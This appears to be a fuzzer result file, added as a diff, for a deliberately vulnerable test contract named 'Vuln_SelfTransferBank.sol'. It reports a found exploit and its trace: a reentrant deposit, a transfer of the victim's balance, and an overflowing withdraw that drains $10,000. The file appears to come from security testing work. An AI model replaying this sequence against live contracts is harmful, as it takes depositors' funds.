@@ -1,0 +1,27 @@
+{
+ "file": "state/Vuln_SelfTransferBank.sol",
+ "seed": 1,
+ "budget": 3000,
+ "found": true,
+ "oracle": "O1+O2",
+ "profit_usd": 18.446744073709553,
+ "victim_loss_usd": 10000.0,
+ "sequences": 291,
+ "txs": 1177,
+ "seconds": 2.642,
+ "corpus": 63,
+ "coverage": 101,
+ "o1_time_hits": 0,
+ "trace": [
+  "agent: target.deposit(10,000e18)  ⟲ khi nhận ETH gọi lại target.deposit(10,000e18) ×2",
+  "agent: target.transfer(agent, view:70a08231(victim))",
+  "agent: target.withdraw(18446744073709551617)",
+  "agent: target.withdraw(view:70a08231(victim))"
+ ],
+ "functions": [
+  "deposit",
+  "transfer",
+  "withdraw"
+ ],
+ "o1_time_example": []
+}
